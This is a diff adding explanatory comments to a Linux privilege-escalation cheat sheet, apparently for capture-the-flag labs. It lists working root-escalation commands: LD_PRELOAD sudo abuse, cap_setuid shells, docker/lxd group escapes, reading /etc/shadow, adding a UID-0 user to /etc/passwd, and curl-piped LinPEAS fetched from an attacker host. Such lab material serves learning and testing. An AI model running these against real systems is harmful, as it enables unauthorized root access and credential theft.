@@ -1024,11 +1024,16 @@ Follow this checklist strictly in order, from the fastest check (0-2 minutes) to
 ```bash
 # Check which commands you can run as root
 #> ALWAYS the first privesc command: in 10 seconds it shows if you already have a direct path to root
+#- sudo -l : lists the commands you can run via sudo (and whether they need a password)
 sudo -l
 
 # If you see NOPASSWD on a binary, check it immediately on GTFOBins (https://gtfobins.github.io/)
 # If you see env_keep+=LD_PRELOAD -> compile and run the shared library:
 #> If sudo preserves LD_PRELOAD, this library loads BEFORE the allowed binary and runs your code as root
+#- gcc -fPIC : generates position-independent code (required for shared libraries)
+#- -shared : produces a shared library (.so) instead of an executable
+#- -nostartfiles : doesn't link the startup files (lets you use _init as entry point)
+#- sudo LD_PRELOAD=/tmp/pe.so <cmd> : forces your library to preload before the allowed command
 printf '%s\n' \
   '#define _GNU_SOURCE' \
   '#include <stdio.h>' \
@@ -1048,14 +1053,17 @@ Capabilities grant root privileges to individual binaries without the SUID bit:
 ```bash
 # Search for every capability enabled on the filesystem
 #> Capabilities are a "modern" SUID often forgotten by scanners: always check them separately
+#- getcap -r / : recursively searches from / for files with capabilities set
 getcap -r / 2>/dev/null
 
 # If you find cap_setuid on python:
 #> With cap_setuid the binary can become root on its own: set UID 0 and open a root shell
+#- os.setuid(0) : sets the effective UID to 0 (root), possible thanks to the cap_setuid capability
 python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 
 # If you find cap_setuid on perl:
 #> Same principle on perl: if it has cap_setuid, become root and run a shell
+#- POSIX::setuid(0) : sets the UID to 0 before launching the shell
 perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash";'
 ```
 
@@ -1063,14 +1071,18 @@ perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash";'
 ```bash
 # Find every binary with the SUID bit set (runs as the owning user, typically root)
 #> Non-standard SUID binaries are the classic check: compare each one against the GTFOBins table below
+#- find / -perm -u=s : finds files with the SUID bit set
+#- -type f : regular files only
 find / -perm -u=s -type f 2>/dev/null
 
 # Find every binary with the SGID bit set (runs with the owning group's permissions)
 #> SGID grants the owning group's privileges: less common than SUID but same abuse principle
+#- -perm -g=s : finds files with the SGID bit set
 find / -perm -g=s -type f 2>/dev/null
 
 # Find SUID or SGID at the same time (octal /6000)
 #> A single search equivalent to the two above, handy when you want only one command to run
+#- -perm /6000 : finds files with SUID OR SGID set (6000 = setuid+setgid in octal)
 find / -perm /6000 -type f 2>/dev/null
 ```
 
@@ -1098,6 +1110,10 @@ Check with the `id` command whether your user belongs to privileged groups:
 # --- DOCKER GROUP ---
 #> Being in the docker group is equivalent to root: mount the whole host filesystem in a container and edit it freely
 # Create a container with the host's root '/' filesystem mounted into /mnt
+#- -v /:/mnt : mounts the host's root inside the container at /mnt
+#- --rm : removes the container on exit
+#- -it : interactive mode with a terminal
+#- chroot /mnt sh : uses the host filesystem as root and opens a shell (you are root on the host)
 docker run -v /:/mnt --rm -it alpine chroot /mnt sh
 ```
 
@@ -1105,6 +1121,9 @@ docker run -v /:/mnt --rm -it alpine chroot /mnt sh
 # --- LXD / LXC GROUP ---
 #> Same principle as docker: in the lxd group you start a privileged container with the host disk mounted and you are root
 # Initialize lxd and import a privileged Alpine container
+#- lxc init ... -c security.privileged=true : creates a privileged container (no UID isolation)
+#- config device add ... disk source=/ path=/mnt/root recursive=true : mounts the host root into the container
+#- lxc exec ignite /bin/sh : opens a shell in the container from which you read/write the host filesystem
 lxc init alpine-image ignite -c security.privileged=true
 lxc config device add ignite mydevice disk source=/ path=/mnt/root recursive=true
 lxc start ignite && lxc exec ignite /bin/sh
@@ -1114,6 +1133,8 @@ lxc start ignite && lxc exec ignite /bin/sh
 # --- DISK GROUP ---
 #> The disk group gives raw access to the device: bypass every filesystem permission by reading the disk directly
 # Raw access to the /dev/sda device to extract any file
+#- debugfs /dev/sda1 : opens the filesystem at a low level (ignores VFS permissions)
+#- -R '<command>' : runs a single debugfs command and exits (here reads a root file)
 debugfs /dev/sda1 -R 'cat /root/root.txt'
 ```
 
@@ -1121,6 +1142,8 @@ debugfs /dev/sda1 -R 'cat /root/root.txt'
 # --- ADM / SHADOW GROUP ---
 #> The shadow group reads /etc/shadow (root's crackable hash); adm reads logs, which can contain anything
 # Direct read of log files or password hashes
+#- cat /etc/shadow : reads the password hashes (possible if you're in the shadow group)
+#- grep -r : recursive search through the logs; -n line number; -w whole word; -i case-insensitive
 cat /etc/shadow
 grep -rnwi "password" /var/log/ 2>/dev/null
 ```
@@ -1133,6 +1156,7 @@ When a Python script can be run via `sudo`, you can abuse the `.pth` file mechan
 ```bash
 # 1. Check PYTHONPATH directories or writable module folders:
 #> .pth files in the module path are run AUTOMATICALLY when Python starts: look for writable folders here
+#- python3 -c 'import sys; print(sys.path)' : prints the folders where Python looks for modules (and .pth files)
 python3 -c 'import sys; print(sys.path)'
 
 # 2. If a modules/plugins directory is writable (e.g. /opt/tools/plugins/), inject a .pth file:
@@ -1188,10 +1212,14 @@ Essential for spotting periodic root scripts that don't show up in `/etc/crontab
 ```bash
 # 1. Download and run pspy64 in /dev/shm:
 #> With no special privileges, see every process starting on the system in real time
+#- curl -s -o /dev/shm/pspy64 : silently downloads the binary into RAM; chmod +x makes it executable
 curl -s http://$TUN0/pspy64 -o /dev/shm/pspy64 && chmod +x /dev/shm/pspy64
 
 # 2. Monitor commands run with UID=0
 #> Catches root cron/scripts that don't appear in /etc/crontab (custom timers, jobs started by other services)
+#- -p : also monitors process creation/death
+#- -f : monitors filesystem events
+#- -i 1000 : scan interval in milliseconds
 /dev/shm/pspy64 -pf -i 1000
 ```
 
@@ -1211,6 +1239,8 @@ If a Node.js process runs as root with `--inspect` enabled on `127.0.0.1:9229`:
 ```bash
 # 1. On the target: expose port 9229 to your Kali machine with Chisel
 #> The Node debug port is localhost-only: you need to tunnel it all the way to you to reach it
+#- chisel client $TUN0:8000 : connects to the Chisel server on your Kali box
+#- R:9229:127.0.0.1:9229 : reverse forward — port 9229 on Kali → the target's local 9229 (Node debug)
 ./chisel client $TUN0:8000 R:9229:127.0.0.1:9229
 
 # 2. On your Kali machine: open Google Chrome or Chromium and go to:
@@ -1229,10 +1259,13 @@ If `/etc/passwd` is writable by unprivileged users:
 ```bash
 # Generate a hash for the password you want (e.g. 'password123')
 #> A writable /etc/passwd = instant root: generate the hash of the password you want to use
+#- openssl passwd -1 : generates a hash in MD5-crypt format (compatible with /etc/passwd)
+#- -salt htb : uses a fixed salt (makes the hash reproducible)
 PASS_HASH=$(openssl passwd -1 -salt htb password123)
 
 # Add a new account with UID:GID = 0:0
 #> UID and GID 0 make the new user fully equivalent to root
+#- echo "...:0:0:...:/bin/bash" >> /etc/passwd : appends a user line with UID/GID 0 (equivalent to root)
 echo "root2:${PASS_HASH}:0:0:root:/root:/bin/bash" >> /etc/passwd
 
 # Switch directly to the newly created root account
@@ -1253,6 +1286,8 @@ If a root daemon communicates over a local Unix socket (`/run/app.sock`) passing
 ```bash
 # Run directly in memory without saving the file to disk:
 #> Once manual checks are exhausted: LinPEAS automatically finds what you might have missed
+#- curl -s ... | bash : downloads and runs the script on the fly, without writing it to disk
+#- | tee /dev/shm/linpeas_out.txt : shows the output and keeps a copy in RAM to re-read it
 curl -s http://$TUN0/linpeas.sh | bash | tee /dev/shm/linpeas_out.txt
 
 # --- LINPEAS VISUAL TRIAGE GUIDE ---
@@ -1270,15 +1305,20 @@ If the kernel is outdated or vulnerable to known local bugs:
 ```bash
 # Check the exact kernel version:
 #> Last resort when nothing else works: the exact version tells you if it's vulnerable to a known kernel exploit
+#- uname -a : prints all system info (kernel, version, architecture)
 uname -a
 
 # --- SHARED OBJECT (.so) HIJACKING & RPATH ---
 # 1. Check if the SUID binary has RPATH or RUNPATH set to writable folders:
 #> A writable RPATH makes the SUID binary load your library instead of the system one: RCE as root
+#- readelf -d : shows the ELF's dynamic section (dependencies, RPATH/RUNPATH)
+#- grep -E 'RPATH|RUNPATH' : filters the library search paths baked into the binary
 readelf -d /path/to/binary 2>/dev/null | grep -E 'RPATH|RUNPATH'
 
 # 2. Identify missing libraries loaded at startup with strace:
 #> If the binary looks for a .so that doesn't exist, you can provide it at the right spot and have it executed
+#- strace : traces the binary's system calls
+#- grep -iE 'open|access|no such file' : filters attempts to open missing files/libraries
 strace /path/to/binary 2>&1 | grep -iE 'open|access|no such file'
 
 # 3. Compile the missing library with a root payload:
